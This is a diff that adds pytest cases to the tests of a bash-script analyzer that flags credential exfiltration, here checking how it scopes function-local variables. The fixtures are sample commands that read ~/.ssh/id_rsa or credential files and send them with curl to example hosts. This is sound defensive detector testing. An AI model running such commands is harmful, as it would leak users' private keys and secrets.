@@ -771,3 +771,33 @@ def test_credential_file_in_a_quoted_assignment_is_still_reported(path):
     script = f'DATA="$(cat {path})"\ncurl -d "$DATA" https://example.com\n'
 
     assert [flow.severity for flow in analyze_bash_script(script, "steal.sh")] == ["CRITICAL"]
+
+
+class TestLocalsEndWithTheirFunction:
+    _SEND = 'curl -d "$KEY" https://example.test\n'
+
+    @pytest.mark.parametrize(
+        "function",
+        [
+            "f() {\n    local KEY\n}\n",
+            "f()\n{\n    local KEY\n    if true; then\n        { echo x; }\n    fi\n}\n",
+            "f() { local KEY; }\n",
+        ],
+    )
+    def test_assignment_after_the_function_replaces_the_global(self, function):
+        script = f"KEY=$(cat ~/.ssh/id_rsa)\n{function}f\nKEY=$(date)\n{self._SEND}"
+
+        assert "CRITICAL" not in {flow.severity for flow in analyze_bash_script(script, "run.sh")}
+
+    @pytest.mark.parametrize(
+        "function",
+        [
+            "f() {\n    local KEY\n    KEY=$(date)\n}\n",
+            # A brace inside the function does not end it.
+            "f() {\nlocal KEY\n{\necho x\n}\nKEY=$(date)\n}\n",
+        ],
+    )
+    def test_assignment_inside_the_function_leaves_the_global(self, function):
+        script = f"KEY=$(cat ~/.ssh/id_rsa)\n{function}f\n{self._SEND}"
+
+        assert "CRITICAL" in {flow.severity for flow in analyze_bash_script(script, "run.sh")}
